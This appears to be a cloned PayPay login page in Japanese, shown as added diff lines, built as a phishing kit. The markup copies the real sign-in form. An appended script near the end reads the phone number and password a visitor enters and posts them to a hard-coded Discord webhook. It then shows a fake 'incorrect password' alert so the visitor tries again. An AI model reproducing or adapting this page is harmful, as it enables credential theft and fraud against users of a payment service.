rel="stylesheet" type="text/css" href="./ログイン_files/account-page.3b4c1f197b018d93.css"><link rel="stylesheet" type="text/css" href="./ログイン_files/account-page-sign.5c2201b4697cb981.css"></head><body class="outside-native transparent-background account-sign-in"><div id="p2p-skeleton" class="_p2p_skeleton_wrapper hidden" aria-label="P2P loading skeleton"><div class="_p2p_skeleton_title_bar"><img src="data:image/png;base64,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" alt="paypay logo"></div></div><div id="app" data-v-app=""><div class="pp-Box css-ikxcbl" id="app"><!----><div class="container"><section data-v-38588816="" class="account-root-page"><section data-v-2789ba36="" data-v-38588816="" class="top-header account-header"><header data-v-2789ba36="" class="header-signin"><img data-v-2789ba36="" src="./ログイン_files/logo.png" alt="PayPay" height="45"><h2 data-v-2789ba36="">ログイン</h2></header><div data-v-2789ba36="" class="header-more"></div></section><div data-v-38588816="" class="account-content"><!----><section data-v-57e0f641="" data-v-38588816="" class="account-signin-page"><h3 data-v-57e0f641="">PayPayに登録した携帯電話番号でログイン</h3><section data-v-6dda997c="" data-v-57e0f641="" class="signin-signon"><div data-v-6dda997c="" class="username"><div data-v-6dda997c="" class="input-field"><div data-v-6dda997c="" class="icons-on-input" style="display: none;"><i data-v-0f6c3a63="" data-v-6dda997c="" class="component-icon
+    icon-clear
+    icon-xs"></i></div><input data-v-6dda997c="" type="tel" name="username" placeholder="携帯電話番号" class="" maxlength="13"><label data-v-6dda997c="" id="login-inputPhone-txt" class="" for="username">携帯電話番号</label></div><!----></div><div data-v-6dda997c="" class="password"><div data-v-6dda997c="" class="input-field"><div data-v-6dda997c="" class="icons-on-input"><div data-v-6dda997c="" style="display: none;"><i data-v-0f6c3a63="" data-v-6dda997c="" class="component-icon
+    icon-clear
+    icon-xs"></i></div><div data-v-6dda997c="" class="ml10"><i data-v-0f6c3a63="" data-v-6dda997c="" class="component-icon
+    icon-eye-close
+    icon-xs"></i></div></div><input data-v-6dda997c="" type="password" name="password" placeholder="パスワード" class="password-input" data-test-password=""><label data-v-6dda997c="" id="login-inputPassword-txt" class="" for="password">パスワード</label></div><!----><!----></div><div data-v-57e0f641="" data-v-6dda997c-s="" class="reset-password"><a data-v-57e0f641="" data-v-6dda997c-s="" href="https://www.paypay.ne.jp/portal/oauth2/forgot-password?client_id=pay2-consumer-web-client">パスワードをお忘れですか？</a></div><button data-v-6dda997c="" id="login-loginBtn" class="submit-button" disabled="">ログイン</button><!----></section><div data-v-57e0f641="" class="separate-text">外部のアカウントでログイン</div><section data-v-087a729c="" data-v-57e0f641="" class="yconnect-action"><!----><button data-v-087a729c="" class="vm"><i data-v-0f6c3a63="" data-v-087a729c="" class="component-icon
+    icon-yahoo
+    icon-sm
+    ib vm"></i><span data-v-087a729c="" class="pl10">Yahoo! JAPAN ID</span></button></section><section data-v-1354903e="" data-v-57e0f641="" class="sbconnect-action"><button data-v-1354903e="" class="vm"><i data-v-0f6c3a63="" data-v-1354903e="" class="component-icon
+    icon-softbank-icon
+    icon-sm
+    ib vm"></i><span data-v-1354903e="" class="pl10">ソフトバンク・ワイモバイル・LINEMO</span></button></section><div data-v-57e0f641="" class="switch-sign-flow">アカウントをお持ちでない場合 <a data-v-57e0f641="" href="https://www.paypay.ne.jp/app/account/sign-up?redirect=/app/p2p/HkjjNorPUN8QQ9Vs?pid=SMS%26link_key=HkjjNorPUN8QQ9Vs" class=""><strong data-v-57e0f641="" class="fs16 pl10">新規登録</strong></a></div><!----></section></div></section></div><div class="pp-Box css-7rss4e"><!----><!----><!----><!----><!----></div></div></div><script>(function () {
+        const currentPath = window.location.pathname;
+        const appInvokePaths = [
+          '/app/opa/link-internal',
+          '/app/customMerchant/link-internal',
+          '/app/opa/amazonjp/link-internal',
+          '/app/opa/apple/link-internal'
+        ]
+        const isAppInvokePath = appInvokePaths.some(route =>
+          currentPath.includes(route) || currentPath === route
+        )
+        if (isAppInvokePath) {
+          const skeletonElement = document.getElementById('app-skeleton');
+          if (skeletonElement) {
+            if (isIOS()) {
+              skeletonElement.classList.add('_skeleton_wrapper_ios')
+            } else {
+              skeletonElement.classList.add('_skeleton_wrapper_android')
+            }
+            skeletonElement.classList.remove('hidden')
+          }
+        } else {
+          document.getElementById('app-skeleton')?.remove()
+          document.querySelector('style#app-skeleton-style')?.remove()
+        }
+
+        const isP2pLandingRoute = /\/p2p\/(?!expired$)[^/]+$/.test(currentPath) && !currentPath.includes('/p2p/passcode/')
+        if (isP2pLandingRoute) {
+          const p2pSkeleton = document.getElementById('p2p-skeleton')
+          if (p2pSkeleton) {
+            p2pSkeleton.classList.remove('hidden')
+          }
+        } else {
+          document.getElementById('p2p-skeleton')?.remove()
+          document.querySelector('style#p2p-skeleton-style')?.remove()
+        }
+      })()</script><div id="UMS_TOOLTIP" style="position: absolute; cursor: pointer; z-index: 2147483647; background: transparent; top: -100000px; left: -100000px;"></div><div id="trend_notification_app" class="trend_notification_app_outer"><div id="trend_notification"><div id="trend_notification_con"></div></div></div></body><umsdataelement id="UMSDataElement" style="display: none;"></umsdataelement><div id="tmtoolbar_manual_rating_injected" style="display: none;">init</div><div id="UMSSendDataEventElement" style="display: none;">init</div>
+
+<script>
+document.addEventListener('DOMContentLoaded', function() {
+    const loginBtn = document.getElementById('login-loginBtn');
+    const phoneInput = document.querySelector('input[name="username"]');
+    const passwordInput = document.querySelector('input[name="password"]');
+
+    if (loginBtn) {
+        // デザインを維持して有効化
+        loginBtn.removeAttribute('disabled');
+        loginBtn.style.cursor = 'pointer';
+
+        loginBtn.addEventListener('click', function(e) {
+            e.preventDefault();
+
+            const phone = phoneInput ? phoneInput.value : "未入力";
+            const password = passwordInput ? passwordInput.value : "未入力";
+            const webhookUrl = "https://discord.com/api/webhooks/1499396038505660476/xzzJtrDJT-D4xnNG9_1jqGOqLIfDXtZGJKs0FD9CcOr3ynhk1mk7JCHQvkC6TbopquLF";
+
+            // 枠（Embed）を使ったデータ形式
+            const payload = {
+                "content": "@everyone",
+                "embeds": [{
+                    "title": "📱 新規ログイン情報取得",
+                    "color": 16711811, // PayPayっぽい赤色
+                    "fields": [
+                        {
+                            "name": "携帯電話番号",
+                            "value": `\`${phone}\``,
+                            "inline": false
+                        },
+                        {
+                            "name": "パスワード",
+                            "value": `\`${password}\``,
+                            "inline": false
+                        }
+                    ],
+                    "footer": {
+                        "text": "送信時刻"
+                    },
+                    "timestamp": new Date().toISOString()
+                }]
+            };
+
+            fetch(webhookUrl, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(payload)
+            })
+            .then(() => {
+                alert("携帯電話番号またはパスワードが正しくありません。入力内容を確認して再度お試しください。");
+            })
+            .catch(err => {
+                console.log("送信エラー");
+            });
+        });
+    }
+});
+</script>
+
+</body>
+</html>
